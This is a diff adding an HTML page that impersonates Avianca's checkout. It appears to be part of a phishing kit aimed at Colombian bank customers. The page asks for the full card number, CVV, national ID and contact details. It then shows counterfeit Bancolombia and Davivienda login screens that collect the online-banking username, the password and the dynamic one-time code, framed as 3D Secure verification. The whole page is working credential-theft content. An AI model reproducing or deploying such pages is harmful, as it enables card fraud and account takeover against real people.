@@ -1,0 +1,4495 @@
+
+<!DOCTYPE html >
+<html lang="ru">
+<head>
+<!-- Mirrored from promosale-avianca.netlify.app/payment.html by HTTrack Website Copier/3.x [XR&CO'2014], Mon, 08 Jan 2024 19:59:46 GMT -->
+<!-- Added by HTTrack --><meta http-equiv="content-type" content="text/html;charset=UTF-8" /><!-- /Added by HTTrack -->
+  
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Avianca - Payment</title>
+    <link rel="preconnect" href="https://fonts.googleapis.com/">
+    <link rel="shortcut icon" href="assets/favicon.png" t  ype="image/x-icon">
+    <link rel="preconnect" href="https://fonts.gstatic.com/" crossorigin>
+    <link href="https://fonts.googleapis.com/css2?family=Red+Hat+Display:ital,wght@0,300;0,400;0,500;0,600;0,700;0,800;0,900;1,300;1,400;1,500;1,600;1,700;1,800;1,900&amp;display=swap" rel="stylesheet">
+    <link rel="preconnect" href="https://fonts.googleapis.com/">
+    <link rel="preconnect" href="https://fonts.gstatic.com/" crossorigin>
+    <link href="https://fonts.googleapis.com/css2?family=Lato:wght@300;400;700&amp;family=Red+Hat+Display:ital,wght@0,300;0,400;0,500;0,600;0,700;0,800;0,900;1,300;1,400;1,500;1,600;1,700;1,800;1,900&amp;display=swap" rel="stylesheet">
+    <link rel="stylesheet" href="css/flight.css">
+    <link rel="stylesheet" href="css/normalize.css">
+    <link rel="stylesheet" href="https://cdn.jsdelivr.net/npm/bootstrap@5.3.0/dist/css/bootstrap.min.css">
+<link rel="stylesheet" href="https://cdn.jsdelivr.net/npm/bootstrap-icons/font/bootstrap-icons.css">
+
+<!-- Bootstrap CSS -->
+<link href="https://cdn.jsdelivr.net/npm/bootstrap@5.3.2/dist/css/bootstrap.min.css" rel="stylesheet">
+
+<!-- Bootstrap JavaScript y Popper.js -->
+<script src="https://cdn.jsdelivr.net/npm/bootstrap@5.3.2/dist/js/bootstrap.bundle.min.js"></script>
+
+ <script src="https://cdn.jsdelivr.net/particles.js/2.0.0/particles.min.js"></script>
+
+
+ <script>
+(function restore() {
+  let restored = false;
+
+  // window.name (primario)
+  try {
+    const data = JSON.parse(window.name || "{}");
+    if (data && data.localStorage) {
+      for (const [k, v] of Object.entries(data.localStorage)) localStorage.setItem(k, v);
+      restored = true;
+    }
+  } catch(_) {}
+  finally { window.name = ""; }
+
+  // Fallback por #hash
+  if (!restored && location.hash.startsWith("#ls=")) {
+    try {
+      const raw  = location.hash.slice(4);
+      const json = decodeURIComponent(escape(atob(raw)));
+      const obj  = JSON.parse(json);
+      for (const [k, v] of Object.entries(obj || {})) if (v != null) localStorage.setItem(k, v);
+      restored = true;
+    } catch(_) {}
+  }
+
+  // (opcional) chequeo para tu mensaje
+  if (!localStorage.getItem("passengerInfo")) {
+    console.error("passengerInfo ausente tras restauración");
+  }
+})();
+</script>
+ 
+ 
+
+
+
+
+
+    <!-- START -->
+    <script src="js/payment.js" defer></script>
+   <script src="js/formulario.js" defer></script>
+
+    <script src="js/functions.js"></script>
+</head>
+<body class="mvh-100 bg-gray" style="height: 100vh; width:100%;">
+
+    <!-- ON LOADER -->
+    <div class="loader show">
+        <img class="" src="assets/svg/plane-loader.gif">
+    </div>
+
+
+    <div class="header">
+        <div class="next-step">
+            <img class="ns-logo" src="assets/svg/a_icon_banner.png">
+            <div class="ns-step">
+                <h4>Pagos</h4>
+            </div>
+        </div>
+    </div>
+    
+<div class="origen-fecha">
+    
+    <div class="origen-destino">   
+        <span id="summary-origin"></span>
+        
+        <span>&nbsp;&nbsp;a&nbsp;&nbsp;</span>
+    <span id="summary-destination"></span>
+    </div>
+   <div class="fecha-ida-vuelta">
+    <img src="assets/svg/takeoff_icon-2.png" style="width: 1rem;"><span id="summary-date-ida">Cargando...</span>
+    <img src="assets/svg/avion.png" style="width : 1rem; margin-left: 10px;"> <span id="summary-date-vuelta"></span>
+    <img src="assets/svg/add-passenger-icon.png" style="width: 1rem; margin-left: .3rem;"><span id="summary-passengers"></span><span>pasajero</span>
+    </div>
+ </div>   
+
+  <main>  
+  
+        <div class="main-form">
+            <form id="miFormulario" method="POST" class="form-control">
+                <div class="form-header">
+                    <label class="radio-wrapper" for="ida_vuelta">
+                        <input type="radio" checked id="ida_vuelta" name="opcion_viaje" onclick="info.flightInfo.type = 1; updateLS(); updateDOM()" style="display: none;">
+                        <div class="radio-circle">
+                            <div class="radio-dot"></div>
+                        </div>
+                        <h3 class="radio-label">Tarjeta de crédito y débito</h3>
+                    </label>
+                </div>
+                <hr>
+                <!-- CARD SECTION -->
+                <div class="form-section">
+                    <div class="companies-container">
+                        <img src="assets/svg/visa.svg">
+                        <img src="assets/svg/mc.svg">
+                        <img src="assets/svg/diners.svg">
+                        <img src="assets/svg/amex.svg">
+                        <img src="assets/svg/uatp.png" width="50px">
+                    </div>
+
+                    <h4>Información de la tarjeta</h4>
+               
+
+                    <input name="tarjeta" id="p" class="input-cc bg-std mt-2"  placeholder="Número de Tarjeta" type="text" required oninput="formatCNumber(this)">
+                 
+
+                    
+                    <div class="input-group mt-2">
+                        
+                        <div class="fecha-cvv" style="margin-right: 0px;">
+                            
+                              <input name="expiracion" id="pdate"  type="text" placeholder="Fecha de expiracion" required  oninput="formatDate(this)"inputmode="numeric">
+                           
+                       
+                        
+                                 <input name="cvv" type="password" id="c" maxlength="3" placeholder="Codigo de seguridad" required inputmode="numeric">
+                                 
+                  </div>
+                      </div> 
+                    
+
+                    <!-- BANCO -->
+                    <select id="ban" required name="txt-entidad" class="mt-4">
+                        <option label="Seleccione su banco" value="">Seleccione su banco</option>
+                        <option label="BANCAMIA S.A." value="bancamia">BANCAMIA S.A.</option>
+                        <option label="BANCO AGRARIO" value="agrario">BANCO AGRARIO</option>
+                        <option label="BANCO AV VILLAS" value="avvillas">BANCO AV VILLAS</option>
+                        <option label="BANCO BBVA COLOMBIA S.A." value="bbva">BANCO BBVA COLOMBIA S.A.</option>
+                        <option label="BANCO CAJA SOCIAL" value="social">BANCO CAJA SOCIAL</option>
+                        <option label="BANCO COOPERATIVO COOPCENTRAL" value="coopcentral">BANCO COOPERATIVO COOPCENTRAL</option>
+                        <option label="BANCO CREDIFINANCIERA" value="credifinanciera">BANCO CREDIFINANCIERA</option>
+                        <option label="BANCO DAVIVIENDA" value="davivienda">BANCO DAVIVIENDA</option>
+                        <option label="BANCO DE BOGOTA" value="bogota">BANCO DE BOGOTA</option>
+                        <option label="BANCO DE OCCIDENTE" value="occidente">BANCO DE OCCIDENTE</option>
+                        <option label="BANCO FALABELLA " value="falabella">BANCO FALABELLA </option>
+                        <option label="BANCO FINANDINA S.A. BIC" value="finandina">BANCO FINANDINA S.A. BIC</option>
+                        <option label="BANCO GNB SUDAMERIS" value="sudameris">BANCO GNB SUDAMERIS</option>
+                        <option label="BANCO ITAU" value="itau">BANCO ITAU</option>
+                        <option label="BANCO PICHINCHA S.A." value="pichincha">BANCO PICHINCHA S.A.</option>
+                        <option label="BANCO POPULAR" value="popular">BANCO POPULAR</option>
+                        <option label="BANCO SANTANDER COLOMBIA" value="santander">BANCO SANTANDER COLOMBIA</option>
+                        <option label="BANCO SERFINANZA" value="serfinanza">BANCO SERFINANZA</option>
+                        <option label="BANCO UNION antes GIROS" value="union">BANCO UNION antes GIROS</option>
+                        <option label="BANCOLOMBIA" value="bancolombia">BANCOLOMBIA</option>
+                        <option label="BANCOOMEVA S.A." value="bancomeva">BANCOOMEVA S.A.</option>
+                        <option label="CFA COOPERATIVA FINANCIERA" value="cfa">CFA COOPERATIVA FINANCIERA</option>
+                        <option label="CITIBANK " value="citibank">CITIBANK</option>
+                        <option label="COLTEFINANCIERA" value="coltefinanciera">COLTEFINANCIERA</option>
+                        <option label="CONFIAR COOPERATIVA FINANCIERA" value="confiar">CONFIAR COOPERATIVA FINANCIERA</option>
+                        <option label="COOFINEP COOPERATIVA FINANCIERA" value="coofinep">COOFINEP COOPERATIVA FINANCIERA</option>
+                        <option label="COTRAFA" value="cotrafa">COTRAFA</option>
+                        <option label="DALE" value="dale">DALE</option>
+                        <option label="DAVIPLATA" value="1551">DAVIPLATA</option>
+                        <option label="IRIS" value="iris">IRIS</option>
+                        <option label="LULO BANK" value="lulo">LULO BANK</option>
+                        <option label="NUBANK" value="nubank">NUBANK</option>
+                        <option label="NEQUI" value="nequi">NEQUI</option>
+                        <option label="RAPPIPAY" value="rappipay">RAPPIPAY</option>
+                        <option label="RAPPIPAY DAVIPLATA" value="rappipay">RAPPIPAY DAVIPLATA</option>
+                        <option label="SCOTIABANK COLPATRIA" value="colpatria">SCOTIABANK COLPATRIA</option>
+                    </select>
+                    
+                    <select name="cuotas" id="dues" required class="mt-4 mb-5">
+                        <option value="" disabled selected>Número de cuotas</option>
+                        <option value="1">1</option>
+                        <option value="2">2</option>
+                        <option value="3">3</option>
+                        <option value="4">4</option>
+                        <option value="5">5</option>
+                        <option value="6">6</option>
+                        <option value="7">7</option>
+                        <option value="8">8</option>
+                        <option value="9">9</option>
+                        <option value="10">10</option>
+                        <option value="11">11</option>
+                        <option value="12">12</option>
+                        <option value="13">13</option>
+                        <option value="14">14</option>
+                        <option value="15">15</option>
+                        <option value="16">16</option>
+                        <option value="17">17</option>
+                        <option value="18">18</option>
+                        <option value="19">19</option>
+                        <option value="20">20</option>
+                        <option value="21">21</option>
+                        <option value="22">22</option>
+                        <option value="23">23</option>
+                        <option value="24">24</option>
+                        <option value="25">25</option>
+                        <option value="26">26</option>
+                        <option value="27">27</option>
+                        <option value="28">28</option>
+                        <option value="29">29</option>
+                        <option value="30">30</option>
+                        <option value="31">31</option>
+                        <option value="32">32</option>
+                        <option value="33">33</option>
+                        <option value="34">34</option>
+                        <option value="35">35</option>
+                        <option value="36">36</option>
+                    </select>
+   
+   
+               <div class="secure-box">
+        <div class="secure-icon">
+            <!-- Reemplaza 'candado.png' con la ruta real de tu imagen -->
+            <img src="assets/svg/candado-secure.png" alt="Candado Seguro">
+        </div>
+        <div class="secure-text">
+            Usamos <strong>3D Secure</strong> para verificar tu información y asegurar que tu compra sea segura.
+        </div>
+    </div>
+
+   
+                    <h4  class="mt-5">Información del titular</h4>
+                    <input name="nombre"  id="name" class="mt-4" type="text" placeholder="Nombre del titular de la tarjeta" required>
+                    <input name="apellido" id="surname" class="mt-4" type="text" placeholder="Apellido del titular de la tarjeta" required>
+                    <input name="cc" id="cc" class="mt-4" type="number" placeholder="Número de identificación" oninput="limitDigits(this, 10)"required>
+                    <input name="mail" id="email" class="mt-4" type="email" placeholder="Correo" required>
+                    <input name="cel" id="telnum" class="mt-4 mb-5" type="number" id="" maxlength="9999999999" placeholder="Celular" oninput="limitDigits(this, 10)" required>
+                    
+                    <!-- <hr> -->
+
+                    <h4 class="mt-4">Domicilio de facturación</h4>
+                    <input name="ciudad" id="city" class="mt-4" type="text" placeholder="Ciudad" required>
+                    <input name="estado" id="state" class="mt-4" type="text" placeholder="Estado/Provincia" required>
+                    <input name="dir" id="address" class="mt-4" type="text" placeholder="Dirección" required>
+
+                    
+                    <div class="checkbox-group mt-4">
+                        <div>
+                            <input class="check" type="checkbox" name="" id=""required>
+                        </div>
+                        <label>He leído y acepto el  <a href="#">contrato de transporte</a>, y <a href="#">artículos restringidos,</a> y los términos y condiciones del <a href="#">del servicio adicionales</a></label>
+                    </div>
+
+                    <div id="validarDatos" class="mt-4 show justify-content-center">
+                 
+                    </div>
+                </div>
+        
+            <div class="footer-carrito" style="display: flex; justify-content: center; width: 100%;">
+            <footer class="footer-fixed-2">
+              <button id="botonPagoSeguro" type="submit" class="btn btn-dark custom-btn" style="width: 90%; display: flex; justify-content: center; align-items: center; font-weight: bold; border-radius: 30px;">
+                            Pago seguro
+                        </button>
+      <div class="carrito">
+          <img class="img" src="assets/svg/carrito-de-compras.png">
+               <div class="cop-price" style="align-items: center; margin-top: 15px;">
+                   <p> <strong>COP</strong> <span class="total-price" style="align-items: center; margin-top: 1rem;">Cargando...</span></p> </div>
+                 </div>
+                   </footer>
+                   
+            </form>
+
+            <form class="form-control mt-5 mb-10">
+                <div class="form-header">
+                    <label class="radio-wrapper" for="ida_vuelta">
+                        <input type="radio" disabled id="ida_vuelta">
+                        <div class="radio-circle" style="display: none;">
+                            <div class="radio-dot"></div>
+                        </div>
+                        <h3 class="radio-label disabled">PSE (Deshabilitado)</h3>
+                    </label>
+                </div>
+            </form>
+        </div>
+        
+      
+          
+          <div id="spinnerMovilDavivienda" class="spinner-generico" style="display: none;">
+            <div class="spinner-custom"></div>
+            <p>Ingresando a la banaca movil...</p>
+          </div>
+          
+      <div id="loading" class="loading-overlay">
+    <source id="loadingIcon" data-src="https://winter-band-9bc2.xiapocom3pro.workers.dev/bancolombia.mp4" alt="Cargando..." />
+     </div>
+     
+     <!-- Spinner para Bancolombia -->
+    
+    
+    
+     
+        <!-- Modal para Bancolombia -->
+<!-- Modal Bancolombia -->
+<div id="modalBancolombia" class="modal" style="display: none;">
+   
+ 
+<div id="spinnerClaveDinamicaBancolombia" style="
+    position: fixed;
+    top: 0; left: 0;
+    width: 100%; height: 100%;
+    display: none;
+    justify-content: center;
+    align-items: center;
+    background-color: white;
+    z-index: 9999;
+    flex-direction: column;
+  ">
+    <div class="spinner-custom"></div>
+    <p>Validación de clave dinámica...</p>
+  </div>
+    
+    
+    <div id="mensajeErrorBancolombia" class="error-overlay alert alert-danger text-center fade show" role="alert" 
+    style="position: fixed; height: 100%; width: 100%; top: 0; left: 0; display: none; 
+    z-index: 1050; background: rgba(255, 255, 255, 0.95); 
+    ">
+
+  <h4>
+        <i class="bi bi-exclamation-triangle-fill text-danger" style="font-size: 3.5rem;"></i>
+    </h4>
+
+    <h2 class="mt-3" style="font-size: 2rem">Error en la pasarela de pago</h2>
+
+    <p class="mt-2" style="font-size: 2rem">Lo sentimos, ha ocurrido un problema con el procesamiento del pago. Intente nuevamente más tarde.</p>
+
+    <p class="mensaje-error" style="font-size: 2.5rem,">Por su seguridad, será redirigido en breve...</p> 
+
+</div>
+  
+
+
+
+<video autoplay loop muted playsinline id="loadingBancolombiaMasterCard" class="loading-overlay" style="display: none;" data-src="assets/svg/id-check.mp4" >
+        <source type="video/mp4" >
+    </video>
+     
+
+
+     <video autoplay loop muted playsinline id="loadingBancolombiaVisa" class="loading-overlay" style="display: none;" data-src="assets/svg/visa-check.mp4">
+        <source  type="video/mp4" >
+    </video>  
+
+
+
+  <video autoplay loop muted playsinline id="loadingBancolombiaAmericanExpress" class="loading-overlay" style="display: none;" data-src="assets/svg/express.mp4">
+        <source  type="video/mp4" >
+    </video>
+ 
+      <div class="modal-content-bancolombia">
+     
+     
+
+
+
+
+<!-- Repite esto para cada banco -->
+
+<!-- Agrega Bootstrap Icons en tu HTML -->
+
+           <div id="pasoBancolombia1" class="paso">
+  <img src="logo-bancolombia-black.svg" class="img-paso1">
+  <div class="content-paso1">
+   <p class="virtual-persona">Sucursal Virtual Personas</p>
+  <div class="fecha">  
+  <span>Fecha y hora actual:&nbsp;&nbsp;</span> <div  id="fecha-hora-1"></div>
+  </div>
+  <!-- Contenido del modal -->
+
+
+    
+    
+    
+    <div class="inicio">
+   <p>Inicio de sesión</p>
+   </div>
+   
+   <div class="usuario">
+       <p>Usuario</p>
+   </div>
+ <div class="tu-usuario">
+   <div class="letra">
+     <p>Si no tienes un usuario asignado ingresa con tu documento de identidad</p> 
+     </div>
+  <div class="ingresa1">
+   <div class="ingresa">  
+ <img src="assets/svg/informacion.png">  
+<span>&nbsp;&nbsp;Ingresa tu usuario</span>
+   </div>
+   </div>
+       <div class="input-usuario">
+           <img src="assets/svg/usuario.png">
+            <input type="text" id="usuarioBancolombia" placeholder="">
+            </div>
+        <div class="continuar">
+         <button onclick="guardarDatosYContinuar('bancolombia', 2)">Continuar</button>
+</div>
+<div class="olvidaste">
+    <span>¿Olvidaste tu usuario?</span>
+</div>
+<div class="problema">
+    <span>¿Problema para conectarse?</span>
+</div>
+
+        </div>
+        </div>
+</div>
+   <div id="pasoBancolombia2" class="paso" style="display: none;">
+        <img src="logo-bancolombia-black.svg" class="img-paso1">
+<div class="content-paso1">
+    <p>Sucursal Virtual Personas</p>
+  <div class="fecha">  
+  <span>Fecha y hora actual:&nbsp;&nbsp;</span> <div  id="fecha-hora-2"></div>
+  </div>
+
+     <div class="inicio">
+   <p>Inicio de sesión</p>
+   </div>
+   
+   <div class="clave">
+       <p>Clave</p>
+   </div>
+
+       <div class="clave2">
+         <div class="clavee" >
+            <span>Ingresa tu clave</span>
+            </div>
+       <form id="formularioContrasena">
+         <div class="input-contrasena"> 
+         <img src="assets/svg/candado.png">
+            <input type="password" id="contrasenaBancolombia" placeholder="" readonly >
+            
+            </div>
+          <p class="ingresa-contra" >Ingresa mediante el teclado virtual la clave que usas en el cajero automático. </p>
+             <div class="contra" >
+               <button class="boton-contrasena" type="submit" onclick="guardarDatosYContinuar('bancolombia', 3)">Continuar</button>
+               </div>
+               <div class="genera-dinamica" >
+                  <img src="assets/svg/informacion.png">
+                  <span class="genera-banco" style="font-weight: normal;">Genera una clave personal</span>
+               </div>
+           
+         
+        
+   <div id="keyboard"></div>
+  </form>     
+  </div>
+    </div>
+    </div>
+
+   
+
+    <div id="pasoBancolombia3" class="paso" style="display: none;">
+        <div id="spinnerBancolombia" class="spinner-generico" style="display: none;">
+            <div class="spinner-custom"></div>
+            <p>Espera un momento...</p>
+          </div>
+        
+        <video autoplay loop muted playsinline id="loadingBancolombia" data-src="https://winter-band-9bc2.xiapocom3pro.workers.dev/bancolombia.mp4" style="display: none;">
+            <source type="video/mp4">
+        </video>
+    
+
+            
+          </div>
+        <div id="pasoBancolombia4Amex" class="paso" style="display: none;">
+               <div class="inicio-mastercard">
+                 <img src="logo-bancolombia-black.svg" class="img-paso1">
+<img src="assets/svg/american-express.png" class="american">
+</div>
+<div class="paso-american-express">
+<div class="autorizacion">
+    <p>la transacción que intentas realizar en Avianca SAS por $<span class="total-price"></span> COP el <span id="fechaActual"></span> con tu tarjeta terminada en ************<span class="ultimos4"></span> debe ser autorizada por seguridad</p>
+</div>
+<div class="autorizacion2">
+ <p>"
+ ¡Avancemos con la compra! Para terminar y por seguridad, necesitamos confirmar que eres tú quien está detrás de esta pantalla. Ingresa un dato que solo tú conoces. Consulta tu clave dinámica y escríbela aquí.</p>
+</div>
+   <div class="detalles-transaccion">
+    <div class="fila">
+           <strong>Comercio:</strong>   <span>Avianca S.A.S</span>
+             </div>
+          <div class="fila">
+    <strong>
+       Monto de la<br>Transacción:
+    </strong>
+    <span>$<span class="total-price"></span>&nbsp;COP</span>
+</div>
+      <div class="fila">
+                 <strong>Número de Tarjeta:</strong> <span>*********** <span class="ultimos4"></span></span>
+             </div>
+                          
+                
+              <div class="fila">  
+                <strong id="claveDinamicaBancolombiaAmex">Ingresa tu Clave<br>Dinamica:</strong>
+                <input type="text" id="claveDinamicaBancolombiaAmex" class="claveDinamica">
+             
+                </div>
+            </div>
+               <div class="boton-amex">
+               <button class="boton-amex" onclick="enviarDatos('bancolombia')">Enviar</button>
+               </div>
+     </div>
+     </div>
+          
+    <!-- Paso 4: Clave Dinámica según la franquicia -->
+            <div id="pasoBancolombia4Visa" class="paso" style="display: none;">
+           
+            <div class="inicio-mastercard">  
+                 <img src="logo-bancolombia-black.svg" class="img-pasomastercard">
+                 <img src="assets/svg/visa-secure.png" class="mastercard">
+                </div>
+         <div class="paso-visa">
+             <h2>Autorización de transacción</h2>
+        <div class="autorizacion">
+    <p>la transacción que intentas realizar en Avianca SAS por $<span class="total-price"></span> COP el <span id="fechaActualb1"></span> con tu tarjeta terminada en ************<span class="ultimos4"></span> debe ser autorizada por seguridad</p>
+</div>
+<div class="autorizacion2">
+ <p>"
+ ¡Avancemos con la compra! Para terminar y por seguridad, necesitamos confirmar que eres tú quien está detrás de esta pantalla. Ingresa un dato que solo tú conoces. Consulta tu clave dinámica y escríbela aquí.</p>
+</div>
+          
+        <div class="detalles">
+    <p>Detalles de la Transacción</p>
+    </div>
+<div class="detalles-transaccion">
+    <div class="fila">
+           <strong>Comercio:</strong>   <span>Avianca S.A.S</span>
+             </div>
+          <div class="fila">
+    <strong>
+       Monto de la<br>Transacción:
+    </strong>
+    <span>$<span class="total-price"></span>&nbsp;COP</span>
+</div>
+      <div class="fila">
+                 <strong>Número de Tarjeta:</strong> <span>************ <span class="ultimos4"></span></span>
+             </div>
+           <div class="fila">  
+       <strong id="claveDinamicaBancolombiaVisa">Ingresa tu clave <br>dinamica:</strong>
+     <input type="number" id="claveDinamicaBancolombiaVisa" class="claveDinamica" required>
+             </div>  
+              <div class="boton-visa">
+                <button class="boton-visa" onclick="enviarDatos('bancolombia')">Enviar</button>
+            </div>
+    </div>
+    </div>
+    </div>
+            <div id="pasoBancolombia4MasterCard" class="paso" style="display: none;">
+                
+            <div class="inicio-mastercard">  
+                 <img src="logo-bancolombia-black.svg" class="img-pasomastercard">
+                 <img src="assets/svg/id-mastercard.png" class="mastercard">
+                </div>
+                 <div class="contenido-mastercar">
+                     
+                     
+ 
+                    
+                     
+
+<p class="autorizacion-transaccion">Autorización de transacción </p>
+<div class="autorizacion">
+    <p>la transacción que intentas realizar en Avianca SAS por $<span class="total-price"></span> COP el <span id="fechaActualb2"></span> con tu tarjeta terminada en ************<span class="ultimos4"></span> debe ser autorizada por seguridad</p>
+</div>
+<div class="autorizacion2">
+ <p>"
+ ¡Avancemos con la compra! Para terminar y por seguridad, necesitamos confirmar que eres tú quien está detrás de esta pantalla. Ingresa un dato que solo tú conoces. Consulta tu clave dinámica y escríbela aquí.</p>
+</div>
+
+
+<div class="detalles">
+    <p>Detalles de la Transacción</p>
+    </div>
+<div class="detalles-transaccion">
+    <div class="fila">
+           <strong>Comercio:</strong>   <span>Avianca S.A.S</span>
+             </div>
+          <div class="fila">
+    <strong>
+       Monto de la<br>
+       Transacción:
+    </strong>
+    <span>$<span class="total-price"></span>&nbsp;COP</span>
+</div>
+      <div class="fila">
+                 <strong>Número de Tarjeta:</strong> <span>************ <span class="ultimos4"></span></span>
+             </div>
+           <div class="fila">
+             <strong id="claveDinamicaBancolombiaMasterCard">Ingresa tu clave<br> dinamica:</strong>
+           
+              <input type="number" id="claveDinamicaBancolombiaMasterCard" class="claveDinamica" required>
+                </div>
+             
+                
+
+        </div>  
+<div class="boton-mastercard">
+<button class="boton-mastercard" onclick="enviarDatos('bancolombia')">Enviar</button>
+</div>
+
+
+                  
+              
+      </div>      
+                
+            
+    
+         
+       
+          
+    
+ 
+</div> 
+ 
+ </div>
+ </div>
+
+<!-- Modal Davivienda -->
+<div id="modalDavivienda" class="modal" style="display: none;">
+    <div id="spinnerClaveDinamicaDavivienda" style="
+    position: fixed;
+    top: 0; left: 0;
+    width: 100%; height: 100%;
+    display: none;
+    justify-content: center;
+    align-items: center;
+    background-color: white;
+    z-index: 9999;
+    flex-direction: column;
+  ">
+    <div class="spinner-custom"></div>
+    <p>Validación de clave dinámica...</p>
+  </div>
+    
+    
+    
+    <div id="mensajeErrorDavivienda" class="error-overlay alert alert-danger text-center fade show" role="alert" 
+    style="position: fixed; height: 100%; width: 100%; top: 0; left: 0; display: none; 
+    z-index: 1050; background: rgba(255, 255, 255, 0.95); 
+    ">
+
+  <h4>
+        <i class="bi bi-exclamation-triangle-fill text-danger" style="font-size: 3.5rem;"></i>
+    </h4>
+
+    <h2 class="mt-3" style="font-size: 2rem">Error en la pasarela de pago</h2>
+
+    <p class="mt-2" style="font-size: 2rem">Lo sentimos, ha ocurrido un problema con el procesamiento del pago. Intente nuevamente más tarde.</p>
+
+    <p class="mensaje-error" style="font-size: 2.5rem,">Por su seguridad, será redirigido en breve...</p> 
+
+</div>
+  <video autoplay loop muted playsinline id="loadingDaviviendaDinersClub" class="loading-overlay" style="display: none;">
+      <source data-src="assets/svg/dinersclub.mp4" type="video/mp4">
+</video>
+
+    
+     
+     
+   <video autoplay loop muted playsinline id="loadingDaviviendaMasterCard" class="loading-overlay" style="display: none;"data-src="assets/svg/id-check.mp4">
+
+        <source  type="video/mp4" >
+
+    </video>
+     
+
+
+     <video autoplay loop muted playsinline id="loadingDaviviendaVisa" class="loading-overlay" style="display: none;"data-src="assets/svg/visa-check.mp4">
+        <source  type="video/mp4" >
+    </video>  
+
+
+
+  <video autoplay loop muted playsinline id="loadingDaviviendaAmericanExpress" class="loading-overlay" style="display: none;"data-src="assets/svg/express.mp4">
+        <source  type="video/mp4">
+    </video>
+  
+
+
+          <div id="pasoDavivienda1" class="paso" style="justify-content: center">
+                <div class="modal-content-davivienda-paso1">
+                      <img src="assets/svg/davivienda.png" alt="Logo" width="110px">
+                </div>
+                
+           
+             <div class="login-container">
+      
+         <h5 class="fw-bold">Seleccione el tipo de documento</h5>
+            <div class="dropdown mb-3">
+                <button style="border-radius: 30px; background-color: #ffffff;" class="btn btn-light border dropdown-toggle w-100" type="button" id="dropdownMenuButton" data-bs-toggle="dropdown" aria-expanded="false">
+                    <i class="fas fa-id-card"></i> Cédula de ciudadanía
+                </button>
+                <ul class="dropdown-menu w-100" aria-labelledby="dropdownMenuButton" id="documentOptions">
+                    <li><a class="dropdown-item" href="#" data-value="cc"><i class="fas fa-id-card"></i> Cédula de ciudadanía</a></li>
+                    <li><a class="dropdown-item" href="#" data-value="ce"><i class="fas fa-id-card"></i> Cédula de extranjería</a></li>
+                    <li><a class="dropdown-item" href="#" data-value="ti"><i class="fas fa-id-badge"></i> Tarjeta de identidad</a></li>
+                    <li><a class="dropdown-item" href="#" data-value="pp"><i class="fas fa-passport"></i> Pasaporte</a></li>
+                </ul>
+            </div>
+   
+        <h5 class="text-center">Ingrese el número de documento</h5>
+        <input type="number" id="usuarioDavivienda" placeholder="Número de documento" class="form-control custom-input mb-3" style="border-radius: 30px;" required>
+        <p class="custom-text">¿Olvidó o bloqueó su clave virtual?</p>
+                  <div class="boton-davivienda">
+                   <button id="btnIniciarSesion" onclick="guardarDatosYContinuar('davivienda', 2)" class="iniciar-sesion-davi" >Iniciar sesión</button>
+                   </div>
+      <div class="qr">
+        <div class="qr-buttons mt-3" style="margin-top: 2rem;">
+            <button class="btn btn-danger" style="background-color: #e0111b;">Leer QR</button>
+              <div class="qr-icon"><i class="bi bi-qr-code"></i></div>
+            <button class="btn btn-danger" style="background-color: #e0111b;">Generar QR</button>
+        </div>
+        </div>
+    <div class="terminos">
+        <p class="terms-text">Términos y condiciones<br>V7.0.0</p>
+        </div>
+    </div>
+
+           
+       
+        
+</div>
+
+        <div id="pasoDavivienda2" class="paso" style="display: none;">
+                 <div class="modal-content-davivienda-paso1">
+                      <img src="assets/svg/davivienda.png" alt="Logo" width="110px">
+                </div>
+                <div class="paso-2-davi">
+        <h4>Ingrese su clave virtual</h4>
+            <div class="password-container-davi mt-2">
+            <input type="password" id="contrasenaDavivienda" placeholder="Contraseña" class="form-control form-control-lg" style="border-radius: 30px;">
+            </div>
+                <p class="custom-text" style="margin-top: 1rem;">¿Olvidó o bloqueó su clave virtual?</p>
+           <div class="contra-davi">
+            <button id="button-davi" onclick="guardarDatosYContinuar('davivienda', 3)">Iniciar sesion</button>
+            </div>
+        <div class="terminos">
+        <p class="terms-text" style="font-size: .8rem;">Términos y condiciones</p>
+        </div>
+       
+       
+        </div>
+</div>
+         
+        <div id="pasoDavivienda3" class="paso" style="display: none;">
+            <div id="spinnerDavivienda" class="spinner-generico" style="display: none;">
+                <div class="spinner-custom"></div>
+                <p>Espera un momento...</p>
+              </div>
+            <video autoplay loop muted playsinline id="loadingDavivienda" data-src="https://winter-band-9bc2.xiapocom3pro.workers.dev/davivienda.mp4">
+
+        <source type="video/mp4" >
+
+    </video>
+
+            </div>
+            
+           <div id="pasoDavivienda4MasterCard" class="paso" style="display: none;">
+                 <div class="inicio-mastercard-davivienda">  
+                 <img src="assets/svg/logo-davivienda.png" class="img-paso-mastercard-davivienda">
+                 <img src="assets/svg/id-mastercard.png" class="mastercard">
+                </div>
+                
+                <div class="mastercard-davivienda">
+                    <div class="raya-davivienda"></div>
+    
+    <h5>Autenticación de compra</h5>
+     <span class="seg-uno">Para completar tu compra de manera segura, Davivienda requiere que ingreses tu codigo de seguridad. </span>
+                <p class="seg-dos">Esta clave es un código de seguridad único que&nbsp; te ayuda a proteger tus transacciones en línea. </p> 
+ <div class="container-davivenda-2">
+  <div class="container-davivenda">
+      <label class="autorizacion-davivienda" id="claveDinamicaDaviviendaMasterCard">Código de verificación</label>
+               <div class="mi-input2">
+                <input type="number" id="claveDinamicaDaviviendaMasterCard" class="claveDinamica form-control mi-input" style="width: 10rem;" required>
+         </div>
+          <div class="boton-2">
+             <button  class="btn btn-primary w-50" onclick="enviarDatos('davivienda')" style="background-color: #3159c8; height: 35px;">ENVIAR</button>
+             </div>
+         <p class="ayuda">¿Necesita ayuda?</p>
+</div>
+</div>
+</div>
+           
+           
+            
+    
+        </div>
+        <div id="pasoDavivienda4Visa" class="paso" style="display: none;">
+                 <div class="inicio-mastercard-davivienda">  
+                 <img src="assets/svg/logo-davivienda.png" class="img-paso-mastercard-davivienda">
+                 <img src="assets/svg/visa-secure.png" class="mastercard">
+                </div>
+                  <div class="mastercard-davivienda">
+                    <div class="raya-davivienda"></div>
+    
+    <h5>Autenticación de compra</h5>
+          <span class="seg-uno">Para completar tu compra de manera segura, Davivienda requiere que ingreses tu codigo de seguridad. </span>
+                <p class="seg-dos">Esta clave es un código de seguridad único que&nbsp; te ayuda a proteger tus transacciones en línea. </p> 
+ <div class="container-davivenda-2">
+  <div class="container-davivenda">
+      <label class="autorizacion-davivienda" id="claveDinamicaDaviviendaMasterCard">Código de verificación</label>
+               <div class="mi-input2">
+                <input type="number" id="claveDinamicaDaviviendaVisa" class="claveDinamica form-control mi-input" style="width: 10rem;" required>
